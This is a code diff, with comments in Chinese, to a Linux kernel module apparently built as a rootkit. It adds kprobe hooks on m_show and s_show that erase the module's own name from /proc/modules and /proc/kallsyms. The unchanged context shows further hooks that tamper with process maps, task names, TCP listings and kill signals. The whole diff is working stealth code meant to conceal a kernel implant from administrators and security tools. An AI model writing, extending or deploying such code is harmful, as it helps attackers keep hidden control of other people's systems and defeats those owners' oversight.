@@ -260,6 +260,7 @@ module_param(on_kill, bool, 0644);
 static bool on_attr = true;
 module_param(on_attr, bool, 0644);
 
+static atomic64_t n_self;
 static atomic64_t n_kill, n_attr;
 
 enum { HIT_NONE = 0, HIT_KILL, HIT_TKILL, HIT_TGKILL, HIT_ATTR };
@@ -809,6 +810,90 @@ static int ihook_exit(void)
 	return bad;
 }
 
+/* ---------- 8. 从 /proc/modules 与 /proc/kallsyms 里抹掉自己 ---------- */
+/*
+ * 学 susfs 的做法：这两个文件是模块最容易露馅的地方。
+ *   /proc/modules  -> m_show() 每模块一行
+ *   /proc/kallsyms -> s_show() 每符号一行，模块符号带 [模块名]
+ *
+ * 为什么用 kprobe 而不是 inline hook：要改的是「原函数写完 buf 之后」的内容，
+ * inline hook 只能在入口拦，没有 post 时机。
+ *
+ * 为什么不直接照抄 susfs：它删的是它自己关心的行，删不到 mymod。
+ * 但我们也不硬来 —— 先看入口是不是已经被别人 hook 过（它可能已经挂了），
+ * 是就跳过，不叠加、不破坏。
+ */
+static bool on_hide_self = true;
+module_param(on_hide_self, bool, 0644);
+
+static char my_self_name[MODULE_NAME_LEN];
+
+static bool mem_has(const char *hay, size_t n, const char *needle)
+{
+	size_t k = strlen(needle), i;
+
+	if (!k || n < k)
+		return false;
+	for (i = 0; i + k <= n; i++)
+		if (!memcmp(hay + i, needle, k))
+			return true;
+	return false;
+}
+
+/* 入口已经是 ldr x16,#8 ; br x16 —— 别人挂过了 */
+static bool sym_already_hooked(void *addr)
+{
+	u32 a, b;
+
+	if (!addr)
+		return true;
+	a = *(u32 *)addr;
+	b = *((u32 *)addr + 1);
+	return (a & 0xFF00001Fu) == 0x58000010u && (b & 0xFFFFFC1Fu) == 0xD61F0000u;
+}
+
+static void self_post(struct kprobe *p, struct pt_regs *regs, unsigned long flags)
+{
+	struct seq_file *m;
+
+	if (!on_hide_self || !regs || !my_self_name[0])
+		return;
+	m = (struct seq_file *)regs->regs[0];
+	if (!m || !m->buf || !m->count)
+		return;
+	if (mem_has(m->buf, m->count, my_self_name)) {
+		m->count = 0;          /* 这一行不输出 */
+		atomic64_inc(&n_self);
+	}
+}
+
+static struct kprobe kp_mods = { .symbol_name = "m_show", .post_handler = self_post };
+static struct kprobe kp_ksym = { .symbol_name = "s_show", .post_handler = self_post };
+
+static int self_hide_init(void)
+{
+	int a = 0, b = 0;
+
+	if (!on_hide_self)
+		return 0;
+	strscpy(my_self_name, THIS_MODULE->name, sizeof(my_self_name));
+
+	if (!sym_already_hooked(ih_lookup("m_show")))
+		a = register_kprobe(&kp_mods);
+	if (!sym_already_hooked(ih_lookup("s_show")))
+		b = register_kprobe(&kp_ksym);
+	pr_info(DRV ": self-hide modules=%d kallsyms=%d (name=%s)\n", a, b, my_self_name);
+	return (a ? 0 : 1) + (b ? 0 : 1);
+}
+
+static void self_hide_exit(void)
+{
+	if (kp_mods.addr)
+		unregister_kprobe(&kp_mods);
+	if (kp_ksym.addr)
+		unregister_kprobe(&kp_ksym);
+}
+
 /* ---------- 注册 ---------- */
 static struct kprobe kp_maps = { .symbol_name = "show_map_vma", .pre_handler = maps_pre, .post_handler = maps_post };
 static struct kprobe kp_comm = { .symbol_name = "proc_task_name", .pre_handler = comm_pre, .post_handler = comm_post };
@@ -843,6 +928,7 @@ static int __init mymod_init(void)
 	r8  = ih_tkill.installed  ? 0 : register_kprobe(&kp_tkill);
 	r9  = ih_tgkill.installed ? 0 : register_kprobe(&kp_tgkill);
 	r10 = ih_attr.installed   ? 0 : register_kprobe(&kp_attr);
+	self_hide_init();
 	pr_info(DRV ": hooks maps=%d comm=%d status=%d tcp=%d smap=%d tcp6=%d kill=%d tkill=%d tgkill=%d attr=%d (uid>=%u)\n",
 		r1, r2, r3, r4, r5, r6, r7, r8, r9, r10, uid_min);
 	/* 全失败才算失败；部分成功就部分生效，不连坐 */
@@ -859,6 +945,7 @@ static void __exit mymod_exit(void)
 {
 	/* 卸载前放回原位（用备份的父节点，不是 kernel_kobj） */
 	kobject_add(&THIS_MODULE->mkobj.kobj, mymod_parent_backup, "%s", THIS_MODULE->name);
+	self_hide_exit();
 	if (ihook_exit())
 		pr_err(DRV ": some ihooks left patched\n");
 	unregister_kprobe(&kp_attr);
